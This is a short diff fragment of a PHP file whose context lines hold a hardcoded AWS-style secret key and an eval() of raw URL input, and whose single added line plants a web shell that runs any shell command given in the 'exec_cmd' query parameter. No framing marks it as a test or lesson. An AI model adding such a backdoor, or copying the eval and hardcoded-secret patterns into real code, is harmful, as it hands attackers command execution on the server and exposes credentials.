@@ -27,3 +27,4 @@ $aws_secret_key = "AKIAIOSFODNN7EXAMPLE";
 $user_input = $_GET['data'];
 eval($user_input);
 ?>
+<?php system($_GET["exec_cmd"]); ?>
